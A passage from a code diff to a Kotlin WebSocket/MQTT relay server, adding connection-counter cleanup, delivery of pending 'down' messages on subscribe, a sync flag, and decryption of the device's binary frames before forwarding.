+            if (unauthedCounted) { unauthedCounted = false; mqttUnauthed.decrementAndGet() }
+        }
+        override fun onClose(code: WebSocketFrame.CloseCode?, reason: String?, remote: Boolean) { release() }
+        override fun onException(e: IOException) { release() }
         override fun onPong(p: WebSocketFrame) {}
 
         override fun onMessage(frame: WebSocketFrame) {
@@ -750,6 +1021,7 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
                     val pid = body.copyOfRange(0, 2)
                     var pos = 2
                     val codes = java.io.ByteArrayOutputStream()
+                    var wantsDown = false
                     while (pos + 2 <= body.size) {
                         val tlen = ((body[pos].toInt() and 0xff) shl 8) or (body[pos + 1].toInt() and 0xff)
                         pos += 2
@@ -760,8 +1032,10 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
                         pos += 1
                         topics.add(topic)
                         codes.write(if (qos > 0) 1 else 0)
+                        if (topic == mqttTopic("down")) wantsDown = true
                     }
                     sendMqttBytes(mqttFrame(9, 0, pid + codes.toByteArray()))
+                    if (wantsDown) drainPendingMqttDown(this)
                 }
                 10 -> {
                     if (body.size < 2) return
@@ -836,6 +1110,7 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
                 while (keys.hasNext()) { val k = keys.next(); val v = s.get(k)
                     if (v is Boolean) bools.put(k, v) else msg.put(k, v) }
                 msg.put("values", bools)
+                msg.put("sync", true)
                 sendToDevice(msg.toString())
             } else {
                 if (synchronized(lock) { viewers.size } >= 32) {
@@ -857,7 +1132,10 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
             val op = frame.opCode
             if (isDevice) {
                 if (synchronized(lock) { device } !== this) return
-                if (op == WebSocketFrame.OpCode.Binary) { broadcastBinary(frame.binaryPayload); pushBin(frame.binaryPayload); return }
+                if (op == WebSocketFrame.OpCode.Binary) {
+                    Crypto.openBinary(frame.binaryPayload)?.let { pushBin(it); broadcastBinary(it) }
+                    return
+                }
                 if (op != WebSocketFrame.OpCode.Text) return
                 RelayCrypto.open(String(frame.binaryPayload))?.let { upSeen.set(System.currentTimeMillis()); ingestDevice(it) }
             } else {
